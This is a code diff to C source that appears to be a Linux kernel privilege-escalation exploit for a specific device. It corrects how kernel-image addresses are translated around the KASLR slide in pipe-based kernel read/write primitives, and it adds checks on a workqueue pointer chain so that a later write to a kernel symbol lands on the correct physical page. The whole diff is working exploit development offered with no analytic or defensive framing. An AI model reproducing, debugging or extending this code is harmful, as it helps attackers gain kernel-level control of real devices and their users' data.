@@ -593,7 +593,9 @@ static unsigned long long spage_of_linear(unsigned long long addr)
     return VMEMMAP_BASE + (pfn - (g_memstart >> 12)) * STRUCT_PAGE_SIZE;
 }
 
-/* Linear-map alias of a kernel-image symbol (slide included via iomem). */
+/* Linear-map alias of an unslid kernel-image symbol.  g_kimage_phys is the
+ * boot loader's physical load address; g_slide is the separate virtual KASLR
+ * slide and must not be added here. */
 static unsigned long long alias_of_kimg(unsigned long long sym)
 {
     return g_base + g_kimage_phys + (sym - KERNEL_VA_BASE);
@@ -2734,13 +2736,20 @@ static int user_pipe_write(int fd, unsigned char *page,
     ssize_t n;
     int e;
 
-    /* Kernel-image VAs (.data symbols) go through their linear alias.
-     * g_kimage_phys already includes the KASLR slide and callers pass
-     * runtime (slid) VAs, so the slide must not be counted twice. */
-    if (addr >= KERNEL_VA_BASE && addr < KERNEL_VA_BASE + 0x4000000ULL)
+    /* Kernel-image VAs (.data symbols) are static + virtual KASLR slide.
+     * Strip the virtual slide, then translate the unslid static offset to
+     * the boot loader's physical load address.  A range check against the
+     * runtime address itself fails on this device because the virtual
+     * slide is much larger than the image window. */
     {
-        phys = (g_kimage_phys - g_slide) + (addr - KERNEL_VA_BASE);
-        addr = g_base + phys;
+        unsigned long long kva = addr - g_slide;
+
+        if (kva >= KERNEL_VA_BASE &&
+            kva < KERNEL_VA_BASE + 0x4000000ULL)
+        {
+            phys = g_kimage_phys + (kva - KERNEL_VA_BASE);
+            addr = g_base + phys;
+        }
     }
     if (addr < g_base || addr >= 0xffffffc000000000ULL)
         return -1;
@@ -3427,16 +3436,37 @@ static int umhpipe_main(unsigned char *raw)
         static const unsigned long long cands[] = { KERNEL_PHYS_CANDIDATES };
         int found = 0;
 
+        /*
+         * g_kimage_phys is the physical load address and is NOT slid with
+         * the virtual KASLR offset.  Validate the complete
+         * system_unbound_wq -> dfl_pwq -> pool chain for each candidate:
+         * a lone in-range wq value is not proof that the physical base is
+         * right, and accepting a false candidate would make the later
+         * static-symbol write target the wrong RAM page.
+         */
         for (unsigned i = 0;
              i < sizeof(cands) / sizeof(cands[0]) && !found; i++)
         {
-            g_kimage_phys = cands[i] + g_slide;
+            g_kimage_phys = cands[i];
             sym_alias = alias_of_kimg(SYSTEM_UNBOUND_WQ_STATIC);
             if (user_pipe_read(pf[0], mark, sym_alias, &wq, 8) != 8)
                 continue;
             logf("[+] umh phys-cand %#llx -> wq=%#llx\n", cands[i], wq);
-            if (wq >= g_base && wq < 0xffffffc000000000ULL)
-                found = 1;
+            if (wq < g_base || wq >= 0xffffffc000000000ULL)
+                continue;
+            if (user_pipe_read(pf[0], mark, wq, kb, 0x200) != 0x200)
+                continue;
+            pwq = *(unsigned long long *)(kb + WQ_DFL_PWQ_OFF);
+            if (pwq < g_base || pwq >= 0xffffffc000000000ULL)
+                continue;
+            if (user_pipe_read(pf[0], mark, pwq, kb, 0x100) != 0x100)
+                continue;
+            pool = *(unsigned long long *)(kb + PWQ_POOL_OFF);
+            if (pool < g_base || pool >= 0xffffffc000000000ULL)
+                continue;
+            if (*(unsigned long long *)(kb + PWQ_WQ_OFF) != wq)
+                continue;
+            found = 1;
         }
         if (!found)
             park_forever("umh bad wq (no kernel phys candidate matched)");
